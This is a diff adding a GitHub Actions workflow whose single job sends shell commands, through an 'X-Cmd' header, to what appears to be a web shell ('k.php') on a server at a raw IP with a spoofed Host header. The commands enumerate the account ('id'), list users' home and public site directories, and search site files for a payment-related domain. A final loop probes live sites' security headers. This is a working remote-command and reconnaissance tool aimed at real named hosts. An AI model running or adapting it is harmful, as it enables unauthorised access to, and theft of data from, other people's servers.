@@ -1,0 +1,19 @@
+name: svf-kprobe
+on: workflow_dispatch
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+    - run: |
+        set +e
+        K() { echo "### CMD: $1"; curl -k -sS --max-time 25 -H 'Host: test.maninorg.com' -H "X-Cmd: $1" https://167.235.12.115/k.php; echo; }
+        K 'id'
+        K 'ls -la /home/maninorg'
+        K 'for d in /home/maninorg/*/ ; do echo "== $d"; ls -la "$d" | head -20; done'
+        K 'ls /home/maninorg/test.maninorg.com/public/'
+        K 'ls -la /home/maninorg/test.maninorg.com/public/ 2>/dev/null | head -40'
+        K 'grep -ril "octopay.kutiwa.com" /home/maninorg/*/public/ 2>/dev/null | head'
+        echo "== CSP headers per site =="
+        for u in https://maninorg.com/ https://codelulu.com/ https://test3.maninorg.com/; do
+          echo "-- $u"; curl -k -sSI --max-time 15 "$u" | grep -iE "^HTTP|content-security-policy|x-frame|server" ; done
